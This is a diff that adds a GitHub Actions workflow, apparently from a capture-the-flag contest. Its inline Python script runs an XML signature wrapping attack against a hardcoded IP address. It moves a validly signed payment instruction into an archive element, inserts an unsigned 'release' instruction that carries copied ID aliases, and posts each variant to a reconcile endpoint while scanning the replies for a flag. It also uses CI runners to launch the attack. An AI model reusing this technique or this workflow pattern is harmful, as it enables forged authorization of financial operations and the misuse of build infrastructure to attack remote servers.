@@ -1,0 +1,59 @@
+name: Meridian CTF Stage31 XML identifier resolver matrix
+on:
+  push:
+    paths:
+      - '.github/workflows/meridian-stage31.yml'
+  workflow_dispatch:
+permissions:
+  contents: read
+jobs:
+  id-alias:
+    runs-on: ubuntu-latest
+    timeout-minutes: 8
+    steps:
+      - name: Controlled XML ID aliases under original valid issuer signature
+        run: |
+          python3 - <<'PY'
+          import json,re,time,urllib.request,urllib.error,html
+          BASE="http://89.108.127.99:8097"
+          SIGNED=re.compile(rb'<m:Instruction Id="INST-071-A">.*?</m:Instruction>',re.S)
+          FLAG=re.compile(rb'CTF365\{[^}\r\n]{1,250}\}')
+          def send(path,body=None):
+              req=urllib.request.Request(BASE+path,data=body,headers={'User-Agent':'Meridian-Stage31-IdAlias/1.0','Accept':'application/json,*/*',**({'Content-Type':'application/xml'} if body is not None else {})})
+              try:
+                  with urllib.request.urlopen(req,timeout=18) as z:status,data=z.status,z.read(100000)
+              except urllib.error.HTTPError as z:status,data=z.code,z.read(100000)
+              m=FLAG.search(data)
+              if m:print('REAL_FLAG_FOUND',m.group(0).decode('utf-8','replace'),flush=True)
+              try:obj=json.loads(data)
+              except ValueError:obj={}
+              return status,obj,bool(m)
+          with urllib.request.urlopen(BASE+'/api/documents/CLR-2610-071.xml',timeout=18) as r:src=r.read()
+          signed=SIGNED.search(src).group(0)
+          old=b'<m:Operations>'+signed+b'</m:Operations>'
+          assert src.count(old)==1 and src.count(b'<m:Extensions/>')==1
+          core=src.replace(old,b'<m:Operations>@active@</m:Operations>',1).replace(b'<m:Extensions/>',b'<m:Extensions><m:Archive>'+signed+b'</m:Archive>@extra@</m:Extensions>',1)
+          active=(b'<m:Instruction Id="INST-071-POST" @aliases@><m:Batch>CLR-2610-071</m:Batch>'
+                  b'<m:Account>ESCROW-AUDIT-71</m:Account><m:Operation>release</m:Operation>'
+                  b'<m:Amount>0.00</m:Amount><m:Currency>PLN</m:Currency></m:Instruction>')
+          tests=[
+              ('baseline',b'',b''),
+              ('active_xmlid_signed',b'xml:id="INST-071-A"',b''),
+              ('active_id_lower_signed',b'id="INST-071-A"',b''),
+              ('active_id_upper_signed',b'ID="INST-071-A"',b''),
+              ('active_ns_Id_signed',b'm:Id="INST-071-A"',b''),
+              ('active_xmlid_post',b'xml:id="INST-071-POST"',b''),
+              ('active_href_signed',b'ref="#INST-071-A"',b''),
+              ('active_authref_signed',b'AuthorizationRef="INST-071-A"',b'')
+          ]
+          for name,attribute in [('archive_hist_xmlid',b'xml:id'),('archive_hist_lower',b'id'),('archive_hist_upper',b'ID'),('archive_hist_ns',b'm:Id')]:
+              tests.append((name,b'',b'<m:HistoricAuthorization '+attribute+b'="INST-071-A"><m:Reference>INST-071-A</m:Reference></m:HistoricAuthorization>'))
+          for name,attrs,extra in tests:
+              body=core.replace(b'@active@',active.replace(b'@aliases@',attrs),1).replace(b'@extra@',extra,1)
+              assert body.count(signed)==1
+              time.sleep(13)
+              status,obj,flag=send('/api/imports/reconcile',body)
+              print('RECON',name,'HTTP',status,'detail',str(obj.get('detail') or obj.get('error') or '')[:120],'TOKEN',bool(obj.get('reconciliation_token')),flush=True)
+              if status==429 or flag or obj.get('reconciliation_token'):
+                  print('STOP',status);break
+          PY
